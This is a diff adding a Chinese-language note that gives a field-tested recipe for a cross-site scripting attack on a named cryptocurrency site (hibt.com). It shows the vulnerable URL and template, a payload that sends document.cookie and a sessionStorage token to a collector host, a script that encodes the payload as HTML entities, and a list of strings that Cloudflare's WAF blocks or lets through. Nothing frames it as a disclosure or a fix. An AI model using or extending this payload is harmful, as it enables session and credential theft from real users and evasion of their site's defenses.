@@ -1,0 +1,28 @@
+# SSR 属性注入 + toUpperCase：CF WAF 绕过配方（hibt.com 实测）
+
+## 注入点
+GET https://www.hibt.com/coinnews/<prefix>-2
+模板: <a href="/trade/<prefix.toUpperCase()>-USDT">
+→ prefix 未做 HTML 属性转义，%22 可闭合 href。
+
+## prefix（URL 解码后）
+Xz7"><img src=x ONERROR="<ENTITY_JS>" z="z
+
+ENTITY_JS = 仅把 JS 字母转成 HTML 数字实体，符号原样：
+self['docu'+'ment']['bo'+'dy']['inner'+'HTML']+='<img src="http://<COLLECTOR>/?c='+self['docu'+'ment']['coo'+'kie']+'_s='+self['sess'+'ionStorage']['bget'+'_token']+'">'
+
+生成脚本要点：''.join('&#x%x;'%ord(c) if c.isalpha() and c.isascii() else c for c in js)
+URL 编码时只编码 <>" 等必要字符，实体里的 & # ; 保留（不编码也能落地）。
+
+## CF 行为对照（实测）
+403: 字面 document / 'loc'+'ation' / 'loca'+'tion' / 'locat'+'ion' / 'l'+'oc'+'a'+'tion' / ( ) / 小写 onerror / alert( / <script> / <iframe srcdoc>
+200: 大写 ONERROR / &#x6e; 实体字母 / self['docu'+'ment'] / ['coo'+'kie'] / ['sess'+'ionStorage'] / ['inner'+'HTML'] / ['bo'+'dy'] / <img src=x> / http://127.0.0.1:PORT/
+
+## 效果
+真实 Chrome 打开即自动触发（无 hover/click），一次外带 document.cookie + sessionStorage.bget_token。
+静默变体用 innerHTML+=（页面不变形），覆盖变体用 innerHTML=。
+
+## 注意
+- 服务端 toUpperCase 只影响字母，故实体必须只编码字母、不要编码数字（&#120; 会变 &#X120; 失效）。
+- 若目标会 toLowerCase，则改用大写实体 &#X6E; 或大小写无关拼接。
+- WAF 侧的根因是「先实体解码再匹配」，所以任何能被浏览器解码而 WAF 不解码的等价写法（实体/拼接/unicode 转义）都能过。
